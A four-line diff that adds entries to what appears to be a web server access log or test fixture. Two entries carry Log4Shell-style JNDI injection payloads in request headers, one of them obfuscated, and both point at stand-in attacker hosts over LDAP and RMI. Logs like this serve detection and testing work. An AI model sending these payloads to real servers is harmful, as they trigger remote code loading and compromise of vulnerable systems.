@@ -1,0 +1,4 @@
+2026-07-18 10:01:22 GET /  200 curl/7.79
+2026-07-18 10:02:05 GET / 200 "User-Agent: ${jndi:ldap://malicious-example.test:1389/a}"
+2026-07-18 10:02:44 GET /login 401 "X-Api: ${${lower:j}ndi:rmi://evil-example.test/b}"
+2026-07-18 10:03:10 GET /health 200 kube-probe/1.28
